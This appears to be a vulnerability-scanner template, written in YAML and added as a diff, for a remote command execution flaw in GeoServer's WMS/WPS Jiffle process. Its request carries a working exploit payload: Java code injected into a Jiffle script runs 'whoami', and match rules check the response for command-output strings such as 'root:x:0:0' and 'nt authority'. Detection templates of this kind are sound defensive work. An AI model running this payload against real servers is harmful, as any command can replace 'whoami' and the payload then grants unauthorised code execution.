@@ -1,0 +1,123 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1076
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /geoserver/wms
+    Headers: |-
+      Content-Type: application/xml
+      SL-CE-SUID: 3
+    PostData: |-
+      <?xml version="1.0" encoding="UTF-8"?>
+      <wps:Execute version="1.0.0" service="WPS" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns="http://www.opengis.net/wps/1.0.0" xmlns:wfs="http://www.opengis.net/wfs" xmlns:wps="http://www.opengis.net/wps/1.0.0" xmlns:ows="http://www.opengis.net/ows/1.1" xmlns:gml="http://www.opengis.net/gml" xmlns:ogc="http://www.opengis.net/ogc" xmlns:wcs="http://www.opengis.net/wcs/1.1.1" xmlns:xlink="http://www.w3.org/1999/xlink" xsi:schemaLocation="http://www.opengis.net/wps/1.0.0 http://schemas.opengis.net/wps/1.0.0/wpsAll.xsd">
+      <ows:Identifier>ras:Jiffle</ows:Identifier>
+
+      <wps:DataInputs>
+      <wps:Input>
+      <ows:Identifier>coverage</ows:Identifier>
+
+      <wps:Data>
+      <wps:ComplexData mimeType="application/arcgrid">
+      <![CDATA[ncols 720 nrows 360 xllcorner -180 yllcorner -90 cellsize 0.5 NODATA_value -9999 316]]>
+      </wps:ComplexData>
+
+      </wps:Data>
+
+      </wps:Input>
+
+      <wps:Input>
+      <ows:Identifier>script</ows:Identifier>
+
+      <wps:Data>
+      <wps:LiteralData>dest = y() - (500); // */ public class Double { public static double NaN = 0; static { try { java.io.BufferedReader reader = new java.io.BufferedReader(new java.io.InputStreamReader(java.lang.Runtime.getRuntime().exec("whoami").getInputStream())); String line = null; String allLines = " - "; while ((line = reader.readLine()) != null) { allLines += line; } throw new RuntimeException(allLines);} catch (java.io.IOException e) {} }} /**</wps:LiteralData>
+
+      </wps:Data>
+
+      </wps:Input>
+
+      <wps:Input>
+      <ows:Identifier>outputType</ows:Identifier>
+
+      <wps:Data>
+      <wps:LiteralData>DOUBLE</wps:LiteralData>
+
+      </wps:Data>
+
+      </wps:Input>
+
+      </wps:DataInputs>
+
+      <wps:ResponseForm>
+      <wps:RawDataOutput mimeType="image/tiff">
+      <ows:Identifier>result</ows:Identifier>
+
+      </wps:RawDataOutput>
+
+      </wps:ResponseForm>
+
+      </wps:Execute>
+    AdditionalParams: ""
+    Remark: 探测请求：命令注入回显命令输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: "uid=\ngid=\nnt authority\\\nnt authority\\system\nnt-authority\nWindows IP Configuration\nEthernet adapter\nPPP adapter\nroot:x:0:0\nLinux version\ntotal \nDirectory of"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - geoserver
+Tags:
+  - rce
+  - info-leak
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: geoserverwms存在远程命令执行漏洞
+    Description: |-
+      GeoServer 是基于 Java 的软件服务器，允许用户查看和编辑地理空间数据。使用开放地理空间联盟（OGC）提出的开放标准，GeoServer 在地图创建和数据共享方面具有极大的灵活性。前台存在任意命令执行漏洞，攻击者可以直接在web应用中执行系统命令，从而获取敏感信息或者拿下shell权限。
+      命令注入回显命令输出，响应命中任一命令输出特征（uid=/nt authority/ipconfig 等）即判定。
+      命令被禁用、输出被吞或接口需鉴权时漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app.name="GeoServer"
+  en:
+    Name: geoserverwms Remote Command Execution (Echo)
+    Description: |-
+      Command injection echoing command output; any command-output signature (uid=/nt authority/ipconfig etc.) confirms it.
+      Misses when command execution is disabled or output is swallowed; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: geoserverwms
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
